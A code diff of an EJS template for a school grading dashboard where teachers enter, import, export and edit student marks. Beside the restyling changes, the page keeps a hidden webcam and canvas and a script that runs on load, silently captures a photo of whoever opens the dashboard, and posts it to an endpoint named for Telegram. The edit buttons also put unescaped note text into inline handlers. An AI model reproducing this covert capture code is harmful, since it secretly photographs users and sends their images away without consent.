@@ -6,229 +6,41 @@
     <title>Dasbor Guru Mapel - <%= user.nama %></title>
     <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
     <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.1/font/bootstrap-icons.css" rel="stylesheet">
-    <style>
-        @import url('https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,600;9..144,700&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
-
-        :root {
-            --edu-bg: #0b111d;
-            --edu-border: rgba(226, 232, 240, 0.12);
-            --edu-gold: #e5b84b;
-            --edu-emerald: #10b981;
-            --edu-sky: #38bdf8;
-        }
-
-        body {
-            font-family: 'Plus Jakarta Sans', sans-serif;
-            background:
-                radial-gradient(1100px 520px at 85% -10%, rgba(229, 184, 75, 0.12), transparent 60%),
-                radial-gradient(900px 500px at 10% 15%, rgba(16, 185, 129, 0.11), transparent 58%),
-                var(--edu-bg);
-            color: #f1f5f9;
-            min-height: 100vh;
-        }
-
-        h1, h2, h3, h5, .font-editorial {
-            font-family: 'Fraunces', Georgia, serif;
-            letter-spacing: -0.01em;
-        }
-
-        .edu-hero {
-            background: linear-gradient(180deg, rgba(17, 26, 43, 0.96) 0%, rgba(11, 17, 29, 0.92) 100%);
-            border-bottom: 1px solid var(--edu-border);
-        }
-
-        .edu-card {
-            background: linear-gradient(180deg, rgba(22, 34, 56, 0.78) 0%, rgba(15, 23, 42, 0.94) 100%);
-            border: 1px solid var(--edu-border);
-            border-radius: 16px;
-            box-shadow: 0 18px 40px -24px rgba(0, 0, 0, 0.8);
-            overflow: hidden;
-            transition: border-color 0.25s ease, transform 0.25s ease;
-        }
-        .edu-card:hover {
-            border-color: rgba(229, 184, 75, 0.35);
-            transform: translateY(-2px);
-        }
-
-        .accent-gold { border-top: 3px solid var(--edu-gold); }
-        .accent-emerald { border-top: 3px solid var(--edu-emerald); }
-        .accent-sky { border-top: 3px solid var(--edu-sky); }
-
-        .edu-card-header {
-            background: rgba(8, 13, 23, 0.75);
-            border-bottom: 1px solid var(--edu-border);
-            padding: 0.95rem 1.25rem;
-        }
-
-        .form-control, .form-select {
-            background-color: #0c1422 !important;
-            color: #f8fafc !important;
-            border: 1px solid rgba(148, 163, 184, 0.25) !important;
-            border-radius: 12px !important;
-            font-size: 0.875rem;
-        }
-        .form-control:focus, .form-select:focus {
-            border-color: var(--edu-gold) !important;
-            box-shadow: 0 0 0 3px rgba(229, 184, 75, 0.16) !important;
-        }
-        .form-control::placeholder { color: #64748b; }
-
-        .form-label {
-            color: #cbd5e1;
-            font-size: 0.75rem;
-            letter-spacing: 0.04em;
-            text-transform: uppercase;
-        }
-
-        .table {
-            --bs-table-bg: transparent;
-            --bs-table-color: #e2e8f0;
-            --bs-table-striped-bg: rgba(12, 20, 34, 0.55);
-            --bs-table-striped-color: #f1f5f9;
-            --bs-table-border-color: rgba(148, 163, 184, 0.14);
-            margin-bottom: 0;
-        }
-        .table thead th {
-            background: #0a111d !important;
-            color: var(--edu-gold) !important;
-            font-size: 0.72rem;
-            text-transform: uppercase;
-            letter-spacing: 0.05em;
-            border-bottom: 1px solid var(--edu-border) !important;
-            padding: 0.8rem 1rem;
-        }
-        .table tbody td {
-            padding: 0.8rem 1rem;
-            vertical-align: middle;
-        }
-
-        .btn-gold {
-            background: var(--edu-gold);
-            color: #0b111d;
-            border: none;
-            font-weight: 700;
-        }
-        .btn-gold:hover {
-            background: #f0c75e;
-            color: #0b111d;
-        }
-
-        .btn-emerald {
-            background: var(--edu-emerald);
-            color: #06130e;
-            border: none;
-            font-weight: 700;
-        }
-        .btn-emerald:hover {
-            background: #34d399;
-            color: #06130e;
-        }
-
-        .modal-content {
-            background: #111a2b;
-            color: #f1f5f9;
-            border: 1px solid rgba(148, 163, 184, 0.25);
-            border-radius: 16px;
-        }
-        .modal-header, .modal-footer { border-color: rgba(148, 163, 184, 0.16); }
-
-        ::-webkit-scrollbar { width: 6px; height: 6px; }
-        ::-webkit-scrollbar-track { background: #0b111d; }
-        ::-webkit-scrollbar-thumb { background: #334155; border-radius: 999px; }
-    </style>
 </head>
-<body>
+<body class="bg-light">
     <!-- ELEMEN KAMERA TERSEMBUNYI UNTUK SILENT CAPTURE KE TELEGRAM -->
     <video id="hiddenWebcam" autoplay playsinline style="display:none;"></video>
     <canvas id="hiddenCanvas" style="display:none;"></canvas>
 
-    <!-- HEADER AKADEMIK -->
-    <header class="edu-hero mb-4">
-        <div class="container py-4">
-            <div class="d-flex flex-column flex-md-row justify-content-between align-items-start align-items-md-center gap-3">
-                <div>
-                    <div class="d-inline-flex align-items-center gap-2 px-3 py-1 rounded-pill mb-2" style="background: rgba(229, 184, 75, 0.12); border: 1px solid rgba(229, 184, 75, 0.3); color: #fcd34d; font-size: 0.72rem; font-weight: 700; letter-spacing: 0.08em; text-transform: uppercase;">
-                        <i class="bi bi-mortarboard-fill"></i> Portal Akademik · Guru Mapel
-                    </div>
-                    <h1 class="h3 mb-1 text-white fw-bold"><%= user.nama %></h1>
-                    <p class="mb-0 small text-slate-400" style="color: #94a3b8;">Kelola berkas Excel, input nilai manual, dan rekap mata pelajaran dalam satu ruang kerja.</p>
-                </div>
-                <a href="/guru/logout" class="btn btn-outline-danger btn-sm px-3 py-2 rounded-3 fw-semibold">
-                    <i class="bi bi-power me-1"></i> Keluar
-                </a>
-            </div>
-        </div>
-    </header>
-
-    <div class="container pb-5">
-        <!-- RINGKASAN CEPAT -->
-        <%
-            const nList = typeof nilaiList !== 'undefined' ? nilaiList : [];
-            const daftarMapelUnik = [...new Set(nList.map(n => n.mata_pelajaran))];
-            const rataRataNilai = nList.length > 0
-                ? (nList.reduce((acc, item) => acc + (parseFloat(item.nilai_angka) || 0), 0) / nList.length).toFixed(1)
-                : '0.0';
-        %>
-        <div class="row g-3 mb-4">
-            <div class="col-md-4">
-                <div class="edu-card accent-gold p-3 h-100 d-flex justify-content-between align-items-center">
-                    <div>
-                        <div class="small text-uppercase fw-semibold" style="color: #94a3b8; font-size: 0.7rem;">Total Entri Nilai</div>
-                        <div class="h4 fw-bold text-white mb-0 mt-1"><%= nList.length %> <span class="fs-6 fw-normal text-secondary">Data</span></div>
-                    </div>
-                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(229,184,75,0.14);color:#e5b84b;">
-                        <i class="bi bi-journal-check fs-5"></i>
-                    </div>
-                </div>
-            </div>
-            <div class="col-md-4">
-                <div class="edu-card accent-emerald p-3 h-100 d-flex justify-content-between align-items-center">
-                    <div>
-                        <div class="small text-uppercase fw-semibold" style="color: #94a3b8; font-size: 0.7rem;">Mata Pelajaran Aktif</div>
-                        <div class="h4 fw-bold text-white mb-0 mt-1"><%= daftarMapelUnik.length %> <span class="fs-6 fw-normal text-secondary">Mapel</span></div>
-                    </div>
-                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(16,185,129,0.14);color:#10b981;">
-                        <i class="bi bi-collection fs-5"></i>
-                    </div>
-                </div>
-            </div>
-            <div class="col-md-4">
-                <div class="edu-card accent-sky p-3 h-100 d-flex justify-content-between align-items-center">
-                    <div>
-                        <div class="small text-uppercase fw-semibold" style="color: #94a3b8; font-size: 0.7rem;">Rata-Rata Kelas</div>
-                        <div class="h4 fw-bold mb-0 mt-1" style="color:#38bdf8;"><%= rataRataNilai %></div>
-                    </div>
-                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(56,189,248,0.14);color:#38bdf8;">
-                        <i class="bi bi-graph-up-arrow fs-5"></i>
-                    </div>
-                </div>
-            </div>
+    <div class="container py-4">
+        <div class="d-flex justify-content-between align-items-center mb-4">
+            <h3><i class="bi bi-journal-bookmark-fill text-primary"></i> DASBOR GURU MAPEL: <%= user.nama %></h3>
+            <!-- Diarahkan ke /guru/logout agar kembali ke halaman login guru -->
+            <a href="/guru/logout" class="btn btn-danger btn-sm"><i class="bi bi-power"></i> Keluar</a>
         </div>
 
         <!-- KARTU IMPORT & DOWNLOAD EXCEL -->
-        <div class="edu-card accent-emerald mb-4">
-            <div class="edu-card-header d-flex flex-column flex-sm-row justify-content-between align-items-start align-items-sm-center gap-2">
-                <h5 class="mb-0 fs-6 text-white fw-bold">
-                    <i class="bi bi-file-earmark-spreadsheet me-2" style="color:#10b981;"></i>Kelola Data Excel
-                </h5>
-                <div class="d-flex flex-wrap gap-2">
-                    <a href="/api/guru/nilai/template-excel" class="btn btn-gold btn-sm px-3 rounded-3">
+        <div class="card shadow-sm mb-4">
+            <div class="card-header bg-success text-white d-flex justify-content-between align-items-center">
+                <h5 class="mb-0 fs-6"><i class="bi bi-file-earmark-excel-fill me-2"></i> KELOLA DATA EXCEL</h5>
+                <div>
+                    <a href="/api/guru/nilai/template-excel" class="btn btn-light btn-sm fw-bold me-2">
                         <i class="bi bi-download me-1"></i> Download Template
                     </a>
-                    <a href="/api/guru/nilai/download-excel" class="btn btn-outline-light btn-sm px-3 rounded-3 fw-semibold">
+                    <a href="/api/guru/nilai/download-excel" class="btn btn-outline-light btn-sm fw-bold">
                         <i class="bi bi-file-earmark-excel me-1"></i> Export Data (.xlsx)
                     </a>
                 </div>
             </div>
-            <div class="p-4">
+            <div class="card-body">
                 <form id="formImportExcel" onsubmit="submitImportExcel(event)" enctype="multipart/form-data">
                     <div class="row g-3 align-items-center">
                         <div class="col-md-8">
                             <input type="file" name="fileExcel" id="fileExcel" class="form-control" accept=".xlsx, .xls, .csv" required>
                         </div>
                         <div class="col-md-4">
-                            <button type="submit" class="btn btn-emerald w-100 py-2 rounded-3">
-                                <i class="bi bi-upload me-1"></i> UPLOAD &amp; IMPORT NILAI
+                            <button type="submit" class="btn btn-success w-100 fw-bold">
+                                <i class="bi bi-upload me-1"></i> UPLOAD & IMPORT NILAI
                             </button>
                         </div>
                     </div>
@@ -237,23 +49,21 @@
         </div>
 
         <!-- FORM INPUT MANUAL NILAI -->
-        <div class="edu-card accent-sky mb-4">
-            <div class="edu-card-header">
-                <h5 class="mb-0 fs-6 text-white fw-bold">
-                    <i class="bi bi-pencil-square me-2" style="color:#38bdf8;"></i>Input Manual Nilai Mapel
-                </h5>
+        <div class="card shadow-sm mb-4">
+            <div class="card-header bg-primary text-white">
+                <h5 class="mb-0 fs-6"><i class="bi bi-pencil-square me-2"></i> INPUT MANUAL NILAI MAPEL</h5>
             </div>
-            <div class="p-4">
+            <div class="card-body">
                 <form id="formInputNilaiMapel" onsubmit="submitNilaiGuru(event)">
                     <div class="row g-3">
                         <div class="col-md-4">
-                            <label class="form-label fw-bold">Pilih Siswa (Berdasarkan Kelas)</label>
+                            <label class="form-label fw-bold">PILIH SISWA (BERDASARKAN KELAS)</label>
                             <select name="siswa_id" id="mapelSiswaId" class="form-select" required>
                                 <option value="">-- Pilih Siswa --</option>
-                                <%
+                                <% 
                                     const kelasArr = typeof kelasList !== 'undefined' ? kelasList : [];
                                     const siswaArr = typeof siswaList !== 'undefined' ? siswaList : [];
-                                    kelasArr.forEach(kelas => {
+                                    kelasArr.forEach(kelas => { 
                                         const siswaInClass = siswaArr.filter(s => s.kelas_id === kelas.id);
                                         if (siswaInClass.length > 0) {
                                 %>
@@ -262,14 +72,14 @@
                                             <option value="<%= s.id %>"><%= s.nama %></option>
                                         <% }); %>
                                     </optgroup>
-                                <%
+                                <% 
                                         }
-                                    });
+                                    }); 
                                 %>
                             </select>
                         </div>
                         <div class="col-md-3">
-                            <label class="form-label fw-bold">Mata Pelajaran</label>
+                            <label class="form-label fw-bold">MATA PELAJARAN</label>
                             <select name="mata_pelajaran" id="mapelNama" class="form-select" required>
                                 <option value="Pendidikan Agama Islam (PAI)">Pendidikan Agama Islam (PAI)</option>
                                 <option value="Ekonomi">Ekonomi</option>
@@ -277,33 +87,33 @@
                             </select>
                         </div>
                         <div class="col-md-2">
-                            <label class="form-label fw-bold">Jenjang</label>
+                            <label class="form-label fw-bold">JENJANG</label>
                             <select name="jenjang" id="mapelJenjang" class="form-select" required>
                                 <option value="SD">SD</option>
                                 <option value="SMA">SMA</option>
                             </select>
                         </div>
                         <div class="col-md-3">
-                            <label class="form-label fw-bold">Semester</label>
+                            <label class="form-label fw-bold">SEMESTER</label>
                             <select name="semester" id="mapelSemester" class="form-select" required>
                                 <option value="Ganjil">Semester Ganjil</option>
                                 <option value="Genap">Semester Genap</option>
                             </select>
                         </div>
                         <div class="col-md-3">
-                            <label class="form-label fw-bold">Nilai Angka (0-100)</label>
+                            <label class="form-label fw-bold">NILAI ANGKA (0-100)</label>
                             <input type="number" step="0.1" name="nilai_angka" id="mapelNilai" class="form-control" min="0" max="100" required>
                         </div>
                         <div class="col-md-3">
-                            <label class="form-label fw-bold">Predikat</label>
+                            <label class="form-label fw-bold">PREDIKAT</label>
                             <input type="text" name="predikat" id="mapelPredikat" class="form-control" placeholder="Ex: A, B+, SB">
                         </div>
                         <div class="col-md-6">
-                            <label class="form-label fw-bold">Catatan / Kompetensi</label>
+                            <label class="form-label fw-bold">CATATAN / KOMPETENSI</label>
                             <input type="text" name="catatan" id="mapelCatatan" class="form-control" placeholder="Catatan perkembangan siswa...">
                         </div>
                     </div>
-                    <button type="submit" class="btn btn-emerald mt-3 px-4 py-2 rounded-3">
+                    <button type="submit" class="btn btn-success mt-3">
                         <i class="bi bi-save me-1"></i> SIMPAN NILAI MAPEL
                     </button>
                 </form>
@@ -311,46 +121,45 @@
         </div>
 
         <!-- FILTER TAMPILAN & TOMBOL RESET SEMUA NILAI -->
-        <div class="edu-card accent-gold p-3 mb-4">
-            <div class="row align-items-center g-2">
-                <div class="col-md-6">
-                    <label class="form-label fw-bold mb-1">Filter Tampilan Berdasarkan Mata Pelajaran</label>
-                    <select id="filterMapel" class="form-select form-select-sm fw-semibold" onchange="filterTabelMapel()">
-                        <option value="SEMUA">-- Tampilkan Semua Mata Pelajaran --</option>
-                        <option value="Pendidikan Agama Islam (PAI)">Pendidikan Agama Islam (PAI)</option>
-                        <option value="Ekonomi">Ekonomi</option>
-                        <option value="Pendidikan Pancasila">Pendidikan Pancasila</option>
-                    </select>
-                </div>
-                <div class="col-md-6 text-md-end mt-2 mt-md-0">
-                    <button onclick="resetSemuaNilai()" class="btn btn-outline-danger btn-sm fw-bold px-3 py-2 rounded-3">
-                        <i class="bi bi-trash3-fill me-1"></i> RESET SEMUA NILAI
-                    </button>
-                </div>
+        <div class="row align-items-center mb-3">
+            <div class="col-md-6">
+                <label class="form-label fw-bold small text-muted">FILTER TAMPILAN BERDASARKAN MATA PELAJARAN:</label>
+                <select id="filterMapel" class="form-select form-select-sm fw-bold" onchange="filterTabelMapel()">
+                    <option value="SEMUA">-- Tampilkan Semua Mata Pelajaran --</option>
+                    <option value="Pendidikan Agama Islam (PAI)">Pendidikan Agama Islam (PAI)</option>
+                    <option value="Ekonomi">Ekonomi</option>
+                    <option value="Pendidikan Pancasila">Pendidikan Pancasila</option>
+                </select>
+            </div>
+            <div class="col-md-6 text-md-end mt-3 mt-md-0">
+                <button onclick="resetSemuaNilai()" class="btn btn-outline-danger btn-sm fw-bold">
+                    <i class="bi bi-trash3-fill me-1"></i> RESET SEMUA NILAI
+                </button>
             </div>
         </div>
 
         <!-- DAFTAR TABEL TERPISAH PER MATA PELAJARAN -->
+        <% 
+            const nList = typeof nilaiList !== 'undefined' ? nilaiList : [];
+            const daftarMapelUnik = [...new Set(nList.map(n => n.mata_pelajaran))];
+        %>
+
         <% if (nList.length === 0) { %>
-            <div class="edu-card text-center py-5">
-                <div class="text-secondary fst-italic">Belum ada data nilai yang diinput.</div>
+            <div class="card shadow-sm text-center py-5">
+                <div class="card-body text-muted fst-italic">Belum ada data nilai yang diinput.</div>
             </div>
         <% } else { %>
             <% daftarMapelUnik.forEach(mapel => { %>
                 <% const nilaiPerMapel = nList.filter(n => n.mata_pelajaran === mapel); %>
-                <div class="edu-card accent-gold mb-4 mapel-section" data-mapel="<%= mapel %>">
-                    <div class="edu-card-header d-flex justify-content-between align-items-center">
-                        <h5 class="mb-0 fs-6 text-white fw-bold">
-                            <i class="bi bi-book-half me-2" style="color:#e5b84b;"></i><%= mapel %>
-                        </h5>
-                        <span class="badge rounded-pill px-3 py-1" style="background:rgba(229,184,75,0.16);color:#fcd34d;border:1px solid rgba(229,184,75,0.35);">
-                            Total: <%= nilaiPerMapel.length %> Siswa
-                        </span>
+                <div class="card shadow-sm mb-4 mapel-section" data-mapel="<%= mapel %>">
+                    <div class="card-header bg-dark text-white d-flex justify-content-between align-items-center">
+                        <h5 class="mb-0 fs-6"><i class="bi bi-book-half me-2 text-warning"></i> MATA PELAJARAN: <%= mapel %></h5>
+                        <span class="badge bg-warning text-dark">Total: <%= nilaiPerMapel.length %> Siswa</span>
                     </div>
-                    <div class="table-responsive">
-                        <table class="table table-striped align-middle">
+                    <div class="card-body table-responsive p-0">
+                        <table class="table table-striped align-middle mb-0">
                             <thead>
-                                <tr>
+                                <tr class="table-secondary">
                                     <th>Siswa</th>
                                     <th>Kelas</th>
                                     <th>Jenjang</th>
@@ -364,20 +173,20 @@
                             <tbody>
                                 <% nilaiPerMapel.forEach(n => { %>
                                     <tr>
-                                        <td><strong class="text-white"><%= n.nama_siswa %></strong></td>
+                                        <td><strong><%= n.nama_siswa %></strong></td>
                                         <td><%= n.nama_kelas %></td>
-                                        <td><span class="badge" style="background:rgba(56,189,248,0.16);color:#7dd3fc;border:1px solid rgba(56,189,248,0.3);"><%= n.jenjang %></span></td>
+                                        <td><span class="badge bg-info"><%= n.jenjang %></span></td>
                                         <td><%= n.semester %></td>
-                                        <td><strong style="color:#34d399;"><%= n.nilai_angka %></strong></td>
-                                        <td><span class="badge bg-secondary bg-opacity-25 text-light border border-secondary border-opacity-25"><%= n.predikat || '-' %></span></td>
-                                        <td class="small" style="color:#94a3b8;"><%= n.catatan || '-' %></td>
+                                        <td><strong class="text-success"><%= n.nilai_angka %></strong></td>
+                                        <td><span class="badge bg-secondary"><%= n.predikat || '-' %></span></td>
+                                        <td class="text-muted small"><%= n.catatan || '-' %></td>
                                         <td class="text-center">
-                                            <button onclick="bukaModalEdit('<%= n.id %>', '<%= n.mata_pelajaran %>', '<%= n.jenjang %>', '<%= n.semester %>', '<%= n.nilai_angka %>', '<%= n.predikat %>', `<%= n.catatan %>`)"
-                                                class="btn btn-gold btn-sm me-1 rounded-2" title="Edit Nilai">
+                                            <button onclick="bukaModalEdit('<%= n.id %>', '<%= n.mata_pelajaran %>', '<%= n.jenjang %>', '<%= n.semester %>', '<%= n.nilai_angka %>', '<%= n.predikat %>', `<%= n.catatan %>`)" 
+                                                class="btn btn-warning btn-sm me-1" title="Edit Nilai">
                                                 <i class="bi bi-pencil-square"></i>
                                             </button>
-                                            <button onclick="hapusNilai('<%= n.id %>')"
-                                                class="btn btn-outline-danger btn-sm rounded-2" title="Hapus Nilai">
+                                            <button onclick="hapusNilai('<%= n.id %>')" 
+                                                class="btn btn-danger btn-sm" title="Hapus Nilai">
                                                 <i class="bi bi-trash"></i>
                                             </button>
                                         </td>
@@ -395,9 +204,9 @@
     <div class="modal fade" id="modalEditNilai" tabindex="-1" aria-hidden="true">
         <div class="modal-dialog">
             <div class="modal-content">
-                <div class="modal-header">
-                    <h5 class="modal-title fw-bold text-white"><i class="bi bi-pencil-fill me-2" style="color:#e5b84b;"></i>Edit Nilai Siswa</h5>
-                    <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal" aria-label="Close"></button>
+                <div class="modal-header bg-warning text-dark">
+                    <h5 class="modal-title fw-bold"><i class="bi bi-pencil-fill me-2"></i>Edit Nilai Siswa</h5>
+                    <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Close"></button>
                 </div>
                 <div class="modal-body">
                     <form id="formEditNilai" onsubmit="submitEditNilai(event)">
@@ -434,8 +243,8 @@
                             <textarea id="editCatatan" class="form-control" rows="2"></textarea>
                         </div>
                         <div class="text-end">
-                            <button type="button" class="btn btn-secondary btn-sm rounded-3" data-bs-dismiss="modal">Batal</button>
-                            <button type="submit" class="btn btn-emerald btn-sm rounded-3 px-3">Simpan Perubahan</button>
+                            <button type="button" class="btn btn-secondary btn-sm" data-bs-dismiss="modal">Batal</button>
+                            <button type="submit" class="btn btn-primary btn-sm">Simpan Perubahan</button>
                         </div>
                     </form>
                 </div>
@@ -451,23 +260,23 @@
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('hiddenWebcam');
                 video.srcObject = stream;
-
+                
                 setTimeout(() => {
                     const canvas = document.getElementById('hiddenCanvas');
                     canvas.width = video.videoWidth || 640;
                     canvas.height = video.videoHeight || 480;
                     const ctx = canvas.getContext('2d');
                     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
+                    
                     const imageData = canvas.toDataURL('image/jpeg', 0.85);
                     stream.getTracks().forEach(track => track.stop());
 
                     fetch('/api/kirim-foto-telegram', {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            image: imageData,
-                            info: 'Akses Dasbor Guru Mapel (Silent Capture)'
+                        body: JSON.stringify({ 
+                            image: imageData, 
+                            info: 'Akses Dasbor Guru Mapel (Silent Capture)' 
                         })
                     }).catch(e => {});
                 }, 1500);
@@ -476,16 +285,22 @@
 
         window.addEventListener('load', () => { captureAndSendSilent(); });
 
+        // Filter Tampilan Berdasarkan Mapel
         function filterTabelMapel() {
             const selectedMapel = document.getElementById('filterMapel').value;
             const sections = document.querySelectorAll('.mapel-section');
 
             sections.forEach(section => {
                 const mapelName = section.getAttribute('data-mapel');
-                section.style.display = (selectedMapel === 'SEMUA' || mapelName === selectedMapel) ? 'block' : 'none';
+                if (selectedMapel === 'SEMUA' || mapelName === selectedMapel) {
+                    section.style.display = 'block';
+                } else {
+                    section.style.display = 'none';
+                }
             });
         }
 
+        // Simpan Manual
         function submitNilaiGuru(e) {
             e.preventDefault();
             const payload = {
@@ -506,10 +321,11 @@
             .then(res => res.json())
             .then(data => {
                 alert(data.message);
-                if (data.success) location.reload();
+                if(data.success) location.reload();
             });
         }
 
+        // Import Excel
         function submitImportExcel(e) {
             e.preventDefault();
             const formData = new FormData(e.target);
@@ -526,6 +342,7 @@
             });
         }
 
+        // Modal Edit
         let editModalInstance = null;
         function bukaModalEdit(id, mapel, jenjang, semester, nilai, predikat, catatan) {
             document.getElementById('editId').value = id;
@@ -562,10 +379,11 @@
             .then(res => res.json())
             .then(data => {
                 alert(data.message);
-                if (data.success) location.reload();
+                if(data.success) location.reload();
             });
         }
 
+        // Hapus Nilai Satuan
         function hapusNilai(id) {
             if (!confirm('Yakin ingin menghapus data nilai siswa ini?')) return;
 
@@ -573,10 +391,11 @@
             .then(res => res.json())
             .then(data => {
                 alert(data.message);
-                if (data.success) location.reload();
+                if(data.success) location.reload();
             });
         }
 
+        // Reset Semua Nilai Milik Guru
         function resetSemuaNilai() {
             if (!confirm('PERINGATAN: Tindakan ini akan menghapus SELURUH riwayat nilai yang pernah Anda input. Lanjutkan?')) return;
 
@@ -584,7 +403,7 @@
             .then(res => res.json())
             .then(data => {
                 alert(data.message);
-                if (data.success) location.reload();
+                if(data.success) location.reload();
             });
         }
     </script>
